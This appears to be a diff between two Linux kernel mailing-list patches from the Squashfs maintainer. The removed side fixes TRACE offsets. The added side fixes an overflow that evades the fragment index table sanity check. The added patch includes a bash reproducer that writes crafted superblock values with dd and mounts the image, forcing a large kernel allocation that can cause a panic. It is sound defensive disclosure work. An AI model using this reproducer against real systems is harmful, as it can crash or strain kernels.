@@ -1,76 +1,76 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=92.204.81.214
+Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=188.121.53.81
 ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
-	t=1796860294;
-	b=eBWKySIvNn/WyYwEI/P12ttGjxKkAT2HoAfJuVHpUfB3QR4DG+22siSKsrZNY/t6t26Z
-	 JbxyNx/lRtQrSludfIRETcPIQXYjpUhx6SHvr6MYrXivuv7w27hOCsbae4TGwbSTjOYmC
-	 /hN/2VEhjbq4FXWcNsT/fTPra2iAEMa7z0JcjB5yWITYA9//ZkRcz4zyyVh9sxKAxv78y
-	 64Y9z3YPPripszaEwEzK1Vw10wnxCbd30NTW+dECtxEXCSMxb9e6OCXKhzUZ7y1kpLIvP
-	 Wi5evLgFDfovdRvx3RTJIDNTszU4fXTzxzqo2ZQ8sfs+RulonNuey5MePKzaDTVXpNw==
+	t=1796860300;
+	b=mFK04VnTy+CdkgZuLO+LllpnZS+d0IQy7e9+hmrlzht7CCOoLVlAv00i4t0bGSgT1oUV
+	 p899kptI1GnF/GRK6hrZKVBzjYsUFcC3NO0BBVR1TSsExIPlAlhlqx6QcAKG++HWG/GDI
+	 b4+kCOw+ITKGDg+WDOjeaBgcHPXsPeeEaWNFmn+mDHqZ60YjGLJWtcz3P0TTdV0QBvABW
+	 in5tjK4Ai1NiUOr27DLkg5bK6fTSBRE9DUC0f9UiwV7p08kE6rLEGwf+0+/0UxoQ5mMZ1
+	 G1jGPtiJOoP9d5Z9LnStsuoet/u1XESrzcLk/vkTuSjzjkpoaufEtCqWbeTyhdsaZTA==
 ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1796860294;
+	a=rsa-sha256; c=relaxed/relaxed; t=1796860300;
 	h=DMARC-Filter:Received:DKIM-Signature:DKIM-Signature:X-CMAE-Analysis:
 	 Feedback-ID:X-SECURESERVER-ACCT:From:To:Cc:Subject:Date:Message-ID:
 	 X-Mailer:In-Reply-To:References:MIME-Version:
 	 Content-Transfer-Encoding:X-CMAE-Envelope;
-	bh=fUv+Qm1kSWS9V8tHH3RLO8BjRTgWID3AokEIqDg46EU=;
-	b=Y2QxDUoPS/Ye0eBFswoeGEjKe84wd1Y4IgIM+NNB5bNB+tk23x6OodeUHJh6uigqNNqd
-	 ThAOV2xncG0NdfYu5+6EkGJZRM2k5g3eko3K8wT1WFzlUyPD3aDiEAYVv9Gsiq3NegIJV
-	 Y3uiHT/2qbV5PZw3cc3W+x+EE059S1UtFWyuo6gqhsd5SOdMPRpEGcy9rtdv2cH9wZ2af
-	 c7BxZZG53+QGRkiZSmweh8GZOAv99M7EQ2Jk50FrMblxjKmXWwVrj93rXS4Lxt2aboP1x
-	 VjaYXVdqr1Jk6yTGXtu4P0bHxfoSADhrJqGn5pOf0wXFO4VcmaMVk20uftXAq0gy26w==
+	bh=SF3A/wZexxJpxRm3QirD4RbdfvqIqLr5v23fVI65GDc=;
+	b=0bafgIgHUA1qEFrgx903aclp5bOtTpRcKUF8AyC6iuSzcLizuBcqD9wsa9W5nT0BpQNd
+	 a2QdRiClsmy6NAfOO2LCybG3Dg12Pw2eJCO1JkOSnHUqQ7ztvpVQn3ayDBJ8n9ffBKf84
+	 9wqXimsVJwDLwkIg9QT6eu6SW8EGoU6JHdu38gd+8p3JXUStCwY51gMRTpWuKuPINraMc
+	 yRydlD/TcAW657axxcqVpkRyf98nFTHgWniBlLzcp6cFSLdx6ROHANCKqqxYPvD0HqgZC
+	 DKKTOcT7GXe7a7uWmo4jxpBM3VHCjn8ScZVA0edoquPB+12CZa7B0/ij1C02e9ueJkg==
 ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
 	dmarc=pass header.from=squashfs.org.uk;
 	spf=pass smtp.mailfrom=squashfs.org.uk;
-	dkim=pass header.d=secureserver.net header.i=@secureserver.net header.a=rsa-sha256 header.s=secureserver2 header.b="h00/NuIV";
-	dkim=pass header.d=squashfs.org.uk header.i=@squashfs.org.uk header.a=rsa-sha256 header.s=secureserver1 header.b=AurZ8q6q;
-	arc=none smtp.remote-ip=92.204.81.214
-Received: from sxplsmtpa04-08.prod.sxb1.secureserver.net (sxplsmtpa04-08.prod.sxb1.secureserver.net [92.204.81.214])
+	dkim=pass header.d=secureserver.net header.i=@secureserver.net header.a=rsa-sha256 header.s=secureserver2 header.b=Up0i17cB;
+	dkim=pass header.d=squashfs.org.uk header.i=@squashfs.org.uk header.a=rsa-sha256 header.s=secureserver1 header.b=mIFH3QbV;
+	arc=none smtp.remote-ip=188.121.53.81
+Received: from sxplsmtpa04-08.prod.sxb1.secureserver.net (sxplsmtpa04-08.prod.sxb1.secureserver.net [188.121.53.81])
 	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 759E7606A33E
-	for <linux-kernel@vger.kernel.org>; Wed,  9 Dec 2026 23:51:33 +0000 (UTC)
-DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 759E7606A33E
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 69BA4606A69E
+	for <linux-kernel@vger.kernel.org>; Wed,  9 Dec 2026 23:51:39 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 69BA4606A69E
 Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=reject dis=none) header.from=squashfs.org.uk
 Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=squashfs.org.uk
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key, unprotected) header.d=secureserver.net header.i=@secureserver.net header.a=rsa-sha256 header.s=secureserver2 header.b=h00/NuIV;
-	dkim=pass (2048-bit key, unprotected) header.d=squashfs.org.uk header.i=@squashfs.org.uk header.a=rsa-sha256 header.s=secureserver1 header.b=AurZ8q6q
+	dkim=pass (2048-bit key, unprotected) header.d=secureserver.net header.i=@secureserver.net header.a=rsa-sha256 header.s=secureserver2 header.b=Up0i17cB;
+	dkim=pass (2048-bit key, unprotected) header.d=squashfs.org.uk header.i=@squashfs.org.uk header.a=rsa-sha256 header.s=secureserver1 header.b=mIFH3QbV
 Received: from avalon.fritz.box ([82.69.79.175])
 	by :SMTPAUTH: with ESMTPA
-	id bRQyxPP7vdr08bRROxFYOl; Wed, 09 Dec 2026 23:51:19 +0000
+	id bRQyxPP7vdr08bRRUxFYP9; Wed, 09 Dec 2026 23:51:25 +0000
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed; d=secureserver.net;
-	s=secureserver2; t=1796860280;
-	bh=fUv+Qm1kSWS9V8tHH3RLO8BjRTgWID3AokEIqDg46EU=;
+	s=secureserver2; t=1796860286;
+	bh=SF3A/wZexxJpxRm3QirD4RbdfvqIqLr5v23fVI65GDc=;
 	h=From:To:Cc:Subject:Date:In-Reply-To:References;
-	b=h00/NuIVClYK25Ny8yygh0egXRe0gD28xs+ZyDHRP4IIpey2r9QqSBLjZ1G5ee45W
-	 /fkRH2opZPYYmQvmhwTL7WWYW9CF/PBH9i+Z1g5K/UpdatfDMWGARKsqWSw1xQIQlI
-	 ENXwP0X6ra7N2bpOAUovahZt1N6tgxBFYPu6Kz9tN3Ui9hSM42Pu71CiptWQ/eknfC
-	 /uW/hSoC0uRmsUpvv7b+UhXX5Xuzi+I1LNAm856i5hRt2H0cHwy2ZWLkqtHhjdtuE0
-	 alOmgzt0k4qpRCYgEhz0hqCSNe1kWg7SmsPOXp2NPNeNbZ3Y75VeDWNtrEMsLdwHLt
-	 qCp+ercHyB9sw==
+	b=Up0i17cBbQYcmeal/LHvovRGmYASoAXpPMc7wuyJ8R4rnqoQ7XruuBlzZ55mtRPYc
+	 M7NIKiROyl8G9HrpYDXZSjVUM9aw47B6dSIrbDTp5MYFtmXUanxYMmNVNJCPupzLi+
+	 k1VjNbg841xx4LTzI259WYQfMqynugWLgJvs4hXN0aFGtc9hzwW/VMXIWHGV8YO2CO
+	 43vsz8oJhTDGJQeS9RHUn+PK/KQOBJD5FiegwFRNJ0TqTgHaft4mgiPhlclGbR0rVj
+	 wsjFQSbvX97TRtcDn6kVlx/Bh1oSRGCMilNYeRNXkc9z0O3w2jPXcs5E0zVmt+i9hE
+	 UskJV2uJFUhrA==
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed; d=squashfs.org.uk;
-	s=secureserver1; t=1796860280;
-	bh=fUv+Qm1kSWS9V8tHH3RLO8BjRTgWID3AokEIqDg46EU=;
+	s=secureserver1; t=1796860286;
+	bh=SF3A/wZexxJpxRm3QirD4RbdfvqIqLr5v23fVI65GDc=;
 	h=From:To:Cc:Subject:Date:In-Reply-To:References;
-	b=AurZ8q6qQyZDKjMQV1DedF7E2oQHpqh+QpIVmf63h3GkqPflqPBkq1TF5dyDjIggj
-	 cxrUSxvbqxtchO+JVlWBG3yTAo/BakT8mhbc/f4UHpj79NV1RdEqABchNfDkOpQHTA
-	 uxbhqaEpPWDARYNtHZCkpVE+01LLuRHWA9jZSGGKIWvdXJuZPkhB978zwkkME+uVFR
-	 /KYpRfNxBkGnbggqNaR03uYg/Hq0t44inLkmyugo7r86OLG5VIcgmm14WZKM7ok1kN
-	 GcVPxMs5Uv2sr/kP6IuE48TQYwLCuoKesFKg16uk1ARX+aCXJHdwRHIwiDtmLT8suQ
-	 KfpwDfXIU2pmg==
-X-CMAE-Analysis: v=2.4 cv=OJiyTiaB c=1 sm=1 tr=0 ts=6b19e978
+	b=mIFH3QbV6oC3gvL3t1BqZEoLi8o3juhLMMw8NA1PaCty0wjzJ0r/r3CmoDFZ/PPlu
+	 z/Yy1LsWSBmZ0lcSI+nTI4ZWoV41BQtEsYhi1Kgxgd7B8qhkHNOWkH7LC37QYAgW5r
+	 QTvKZg/w6DlJLsp3FD9F6dT2nyWJ6plYTPqWzMcpOyCKjKIawSK9ulV+dXk0SRGdMX
+	 7q38vplYbn8JpOGjKdxz33ermrBvLgNVFpZXYC6XIDjFUTkO5Mneu/uwHd+55Cwc9v
+	 osOmMrYPY1I2I/3xVXSHccrlJKPF9q3Z1F7x/TxTY7Ggjt4lj28LUHHwN7WI7Z3iyW
+	 yGky0h6Actt2A==
+X-CMAE-Analysis: v=2.4 cv=OJiyTiaB c=1 sm=1 tr=0 ts=6b19e97e
  a=84ok6UeoqCVsigPHarzEiQ==:117 a=84ok6UeoqCVsigPHarzEiQ==:17 a=FXvPX3liAAAA:8
- a=x5WS-StmgMfWCMWfo8gA:9 a=UObqyxdv-6Yh2QiB9mM_:22
-Feedback-ID: ecc652ae9b92eea3c4491117fff64296:squashfs.org.uk:ssnet
+ a=F288H1322hZGL3yGUzwA:9 a=UObqyxdv-6Yh2QiB9mM_:22
+Feedback-ID: ee2321e1029ac03637a9118997c4193e:squashfs.org.uk:ssnet
 X-SECURESERVER-ACCT: phillip@squashfs.org.uk
 From: Phillip Lougher <phillip@squashfs.org.uk>
 To: linux-kernel@vger.kernel.org,
 	akpm@linux-foundation.org
 Cc: Phillip Lougher <phillip@squashfs.org.uk>
-Subject: [PATCH v5 08/23] Squashfs: fix offset in squashfs_read_inode() TRACE statements
-Date: Wed,  9 Dec 2026 23:50:34 +0000
-Message-ID: <20261209235049.821595-9-phillip@squashfs.org.uk>
+Subject: [PATCH v5 11/23] Squashfs: fix fragment index table length too large exploit
+Date: Wed,  9 Dec 2026 23:50:37 +0000
+Message-ID: <20261209235049.821595-12-phillip@squashfs.org.uk>
 X-Mailer: git-send-email 2.47.3
 In-Reply-To: <20261209235049.821595-1-phillip@squashfs.org.uk>
 References: <20261209235049.821595-1-phillip@squashfs.org.uk>
@@ -84,97 +84,155 @@ List-Owner: <mailto:linux-kernel+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
 Content-Transfer-Encoding: 8bit
-X-CMAE-Envelope: MS4xfA0vuWV5Px2Fc11Ri6eMEv3sBzeh7EB8fXRwNWV7aqz7sjySFPfDX/VLr5bdURimb0Bk1z4uWB8eUSYiTbk9XOaSbvyPk6KxhFNsPVxfAzQC0CEfWjw3
- eG+4s7zCPbSvHZNcOTgOR8yl71UhRWMaCJhOR0QvlphoVDhN88Inm/DpB3Tu4F8ssxwT8LnGhUErrOpR4NM7KxsymI+c66fW7v5D8wazUV/afWAwebudvvOC
- D+lhtpv9dJJzeWlBkV7xSCspzSzkJKVeVf03omPfvgWFuoFZIBs+Zh0yP0sEjc5U
+X-CMAE-Envelope: MS4xfH1P+6B5nSsKS6juua9VBT2go8c82YJByPAYn8pcUoyNnsLLH9664+Bx0GAg4l43A5FBfBm+WLqsdY4/W1x/ulzbiuFcBILa/hJGo7tmqfytYhY5rGLD
+ alhOFXwKF00TyqxqSBFD+9yGW/OI1Q/Dj4bJImsQmsyarW0Qy1uU+53FpnWtICWbjRSs5IgYOiLdX7JTKFNqR7Q5ki0utgrwGFBN/DLT6aLNXArLW+SwKyQv
+ cRHbNzRF9qRf71foOyAKZYrYbBRgLj7ySe1EBDXLDoCiAaKHXWiDoZ5NyIqhFugS
 
-The offset used in the TRACE statements has been advanced past the start
-of the inode header by the squashfs_read_metadata() call.  This means
-the offset printed is incorrect.
+An attacker can manipulate the fragment count and the fragment table
+start values in the superblock, and force the code to kmalloc()
+a 4 Mbyte memory region, or try to allocate larger values which
+will fail with a warning, and which will panic the kernel if panic on
+warn is set.
 
-Fix this by using the original offset, which is obtained by calling
-squashfs_inode_offset(ino).
+If the allocation succeeds, these invalid values will be caught when the
+code tries to read the data from disk, but, this leaves a small time
+window where the 4 Mbyte block is allocated before being freed when
+the mount of the filesystem fails.
+
+The exploit relies on arithmetic overflow to evade the following sanity
+check:
+
+	if (fragment_table_start + length > next_table)
+
+Specifically, the values of fragment_table_start and length can be
+chosen so that they overflow an unsigned long long, and so appear less
+than next_table.
+
+Typically, the maximum memory that can be allocated with kmalloc() is
+4 Mbytes.  So if length is 4 Mbytes, this means fragment_table_start
+needs to be 2^64 - 4 Mbytes, to achieve overflow and produce a zero
+length.
+
+This value is beyond the end of any block device, because the maximum
+block device is 2^63 - 512 in size (LLONG_MAX >> 9 sectors of 512
+bytes).
+
+In practice this means such a large value will be caught when the code
+immediately after allocation tries to read the data off disk:
+
+ 	table = squashfs_read_table(sb, fragment_table_start, length);
+
+However, the code should check for validity before allocating a large
+kmalloc() area, because such allocations can cause memory pressure or
+cause the kernel to panic.
+
+This commit checks that fragment_table_start is not too large, and
+ensures arithmetic overflow does not occur.
+
+Reproducer
+=========
+
+The following script if the eploit works, will fail with the mount
+error
+
+mount: attempt to access beyond end of device
+
+=================================================================
+#!/bin/bash
+
+ARGS="-quiet -no-progress"
+
+finish() {
+	popd 2>&1 > /dev/null
+	rm -rf $DIR
+	exit 1
+}
+
+# Create a Squashfs filesystem with a single file.
+#
+DIR=$(mktemp -d)
+
+pushd $DIR 2>&1 > /dev/null
+
+echo Create the Squashfs filesystem
+
+if ! mksquashfs - img.sqsh -p "/ d 0777 0 0" -p "/file f 0777 0 0 echo hello" $ARGS; then
+	echo Failed to create Squashfs filesystem
+	finish
+
+fi
+
+# The fragments field (fragment count) in the superblock is at offset
+# 16 bytes.
+#
+# Over-write the fragments count with 268,435,456 little-endian.
+# This will make the kernel try to kmalloc() 4 Mbytes to hold the
+# fragment index table.
+#
+
+# Write 268,435,456 in little-endian format to file
+/usr/bin/echo -en "\x00\x00\x00\x10" > file
+
+# Over-write the fragments count in the superblock
+echo Over-write the fragments count in the superblock
+
+dd bs=1 seek=16 if=file of=img.sqsh count=4 conv=notrunc status=none
+
+# The fragment table start (start of the index table) in the superblock
+# is at offset 80 bytes.
+#
+# Over-write the value with 2^64 - 4 Mbytes little-endian.
+# This value with the index table length will overflow an unsigned
+# long long, giving the value 0.  This will evade the sanity check.
+
+# Write 2^64 - 4 Mbytes in little-endian format to file
+/usr/bin/echo -en "\x00\x00\xc0\xff\xff\xff\xff\xff" > file
+
+# Over-write the fragment table start in the superblock
+echo Over-write the fragment table start in the superblock
+
+dd bs=1 seek=80 if=file of=img.sqsh count=8 conv=notrunc status=none
+
+# Mount the filesystem to /mnt
+echo Mount the filesystem to /mnt
+
+# If the eploit works, the mount will fail with
+# mount: attempt to access beyond end of device
+
+if ! mount -t squashfs img.sqsh /mnt; then
+	echo Mount of Squashfs filesystem failed
+	finish
+fi
+
+popd 2>&1 > /dev/null
+
+rm -rf $DIR
+=================================================================
 
 Signed-off-by: Phillip Lougher <phillip@squashfs.org.uk>
 ---
- fs/squashfs/inode.c | 22 ++++++++++++++--------
- 1 file changed, 14 insertions(+), 8 deletions(-)
+v5:
+  - Correct reproducer comment, fragment table offset is at 80 bytes.
+  - When ensuring fragment_table_start is not too large, do not harden
+    the sanity check to check for zero padding between the next table.
+---
+ fs/squashfs/fragment.c | 3 ++-
+ 1 file changed, 2 insertions(+), 1 deletion(-)
 
-diff --git a/fs/squashfs/inode.c b/fs/squashfs/inode.c
-index bc7c81d442f2..66858fabed1a 100644
---- a/fs/squashfs/inode.c
-+++ b/fs/squashfs/inode.c
-@@ -184,7 +184,8 @@ int squashfs_read_inode(struct inode *inode, long long ino)
+diff --git a/fs/squashfs/fragment.c b/fs/squashfs/fragment.c
+index e945d045d55e..d98bf35f9e23 100644
+--- a/fs/squashfs/fragment.c
++++ b/fs/squashfs/fragment.c
+@@ -72,7 +72,8 @@ __le64 *squashfs_read_fragment_index_table(struct super_block *sb,
+ 	 * this check also traps instances where fragment_table_start is
+ 	 * incorrectly larger than the next table start
+ 	 */
+-	if (fragment_table_start + length > next_table)
++	if (fragment_table_start >= next_table ||
++				length > (next_table - fragment_table_start))
+ 		return ERR_PTR(-EINVAL);
  
- 		TRACE("File inode %x:%x, start_block %llx, block_list_start "
- 			"%llx, offset %x\n", squashfs_inode_blk(ino),
--			offset, squashfs_i(inode)->start, block, offset);
-+			squashfs_inode_offset(ino),
-+			squashfs_i(inode)->start, block, offset);
- 		break;
- 	}
- 	case SQUASHFS_LREG_TYPE: {
-@@ -244,7 +245,8 @@ int squashfs_read_inode(struct inode *inode, long long ino)
- 
- 		TRACE("File inode %x:%x, start_block %llx, block_list_start "
- 			"%llx, offset %x\n", squashfs_inode_blk(ino),
--			offset, squashfs_i(inode)->start, block, offset);
-+			squashfs_inode_offset(ino), squashfs_i(inode)->start,
-+			block, offset);
- 		break;
- 	}
- 	case SQUASHFS_DIR_TYPE: {
-@@ -266,7 +268,8 @@ int squashfs_read_inode(struct inode *inode, long long ino)
- 		squashfs_i(inode)->parent = le32_to_cpu(sqsh_ino->parent_inode);
- 
- 		TRACE("Directory inode %x:%x, start_block %llx, offset %x\n",
--				squashfs_inode_blk(ino), offset,
-+				squashfs_inode_blk(ino),
-+				squashfs_inode_offset(ino),
- 				squashfs_i(inode)->start,
- 				le16_to_cpu(sqsh_ino->offset));
- 		break;
-@@ -293,7 +296,8 @@ int squashfs_read_inode(struct inode *inode, long long ino)
- 		squashfs_i(inode)->parent = le32_to_cpu(sqsh_ino->parent_inode);
- 
- 		TRACE("Long directory inode %x:%x, start_block %llx, offset "
--				"%x\n", squashfs_inode_blk(ino), offset,
-+				"%x\n", squashfs_inode_blk(ino),
-+				squashfs_inode_offset(ino),
- 				squashfs_i(inode)->start,
- 				le16_to_cpu(sqsh_ino->offset));
- 		break;
-@@ -337,8 +341,8 @@ int squashfs_read_inode(struct inode *inode, long long ino)
- 		}
- 
- 		TRACE("Symbolic link inode %x:%x, start_block %llx, offset "
--				"%x\n", squashfs_inode_blk(ino), offset,
--				block, offset);
-+				"%x\n", squashfs_inode_blk(ino),
-+				squashfs_inode_offset(ino), block, offset);
- 		break;
- 	}
- 	case SQUASHFS_BLKDEV_TYPE:
-@@ -361,7 +365,8 @@ int squashfs_read_inode(struct inode *inode, long long ino)
- 		squashfs_i(inode)->parent = 0;
- 
- 		TRACE("Device inode %x:%x, rdev %x\n",
--				squashfs_inode_blk(ino), offset, rdev);
-+				squashfs_inode_blk(ino),
-+				squashfs_inode_offset(ino), rdev);
- 		break;
- 	}
- 	case SQUASHFS_LBLKDEV_TYPE:
-@@ -386,7 +391,8 @@ int squashfs_read_inode(struct inode *inode, long long ino)
- 		squashfs_i(inode)->parent = 0;
- 
- 		TRACE("Device inode %x:%x, rdev %x\n",
--				squashfs_inode_blk(ino), offset, rdev);
-+				squashfs_inode_blk(ino),
-+				squashfs_inode_offset(ino), rdev);
- 		break;
- 	}
- 	case SQUASHFS_FIFO_TYPE:
+ 	table = squashfs_read_table(sb, fragment_table_start, length);
 -- 
 2.47.3
 
